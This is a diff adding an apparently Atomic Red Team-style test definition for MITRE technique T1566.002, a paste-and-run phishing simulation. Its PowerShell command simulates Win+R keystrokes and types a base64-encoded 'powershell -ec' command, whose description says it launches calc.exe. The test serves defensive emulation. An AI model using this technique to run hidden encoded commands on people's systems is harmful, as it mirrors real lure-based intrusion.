@@ -1,0 +1,13 @@
+{
+  "ID": "T1566.002",
+  "Title": "Phishing: Spearphishing Link",
+  "Description": "Technique in which adversaries deliver malicious links via phishing emails or campaigns to trick victims into executing commands or downloading malicious content.",
+  "atomic_tests": [
+    {
+      "title": "Paste and run technique",
+      "auto_generated_guid": "bc177ef9-6a12-4ebc-a2ec-d41e19c2791d",
+      "description": "Simulates the paste-and-run technique by programmatically invoking the Windows Run dialog and pasting/executing an encoded PowerShell command that launches calc.exe.",
+      "command": "# Add user32.dll for keybd_event\nAdd-Type @\"\n    using System;\n    using System.Runtime.InteropServices;\n    public class K {\n        [DllImport(\"user32.dll\")]\n        public static extern void keybd_event(byte bVk, byte bScan, uint dwFlags, UIntPtr dwExtraInfo);\n    }\n\"@\n\n# Virtual key codes\n$VK_LWIN, $VK_R, $KEYDOWN, $KEYUP = 0x5B, 0x52, 0x0000, 0x0002\n\n# Open Run dialog (Win+R)\n[K]::keybd_event($VK_LWIN, 0, $KEYDOWN, [UIntPtr]::Zero)\n[K]::keybd_event($VK_R, 0, $KEYDOWN, [UIntPtr]::Zero)\n[K]::keybd_event($VK_R, 0, $KEYUP, [UIntPtr]::Zero)\n[K]::keybd_event($VK_LWIN, 0, $KEYUP, [UIntPtr]::Zero)\n\n# Short delay for Run dialog\nStart-Sleep -Milliseconds 500\nAdd-Type -AssemblyName System.Windows.Forms\n[System.Windows.Forms.SendKeys]::SendWait(\"cmd /c powershell -ec \" + [Convert]::ToBase64String([System.Text.Encoding]::Unicode.GetBytes('#{execution_command}')) + \"{ENTER}\")\n"
+    }
+  ]
+}
